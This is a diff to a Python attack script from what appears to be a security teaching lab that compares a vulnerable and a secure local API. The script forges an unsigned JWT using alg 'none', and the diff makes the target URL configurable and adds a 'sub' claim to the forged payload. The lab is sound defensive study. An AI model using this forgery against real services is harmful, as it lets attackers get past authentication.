@@ -18,9 +18,13 @@ Then:
 import base64
 import json
 
+import os
+
 import requests
 
-BASE_URL = "http://127.0.0.1:5050"
+# Target defaults to the vulnerable API (5050). For the secure API:
+#   TARGET_URL=http://127.0.0.1:5051 python <script>
+BASE_URL = os.environ.get("TARGET_URL", "http://127.0.0.1:5050")
 
 
 def b64url_encode(data: bytes) -> str:
@@ -38,7 +42,7 @@ def build_alg_none_token(payload: dict) -> str:
 def main():
     print("=== Attack 2: Forge token with alg 'none' ===\n")
 
-    forged_payload = {"username": "alice", "role": "user"}
+    forged_payload = {"sub": "alice", "username": "alice", "role": "user"}
     print(f"[*] Crafting unsigned token with payload: {forged_payload}")
     forged_token = build_alg_none_token(forged_payload)
     print(f"[*] Forged alg=none token:\n    {forged_token}\n")
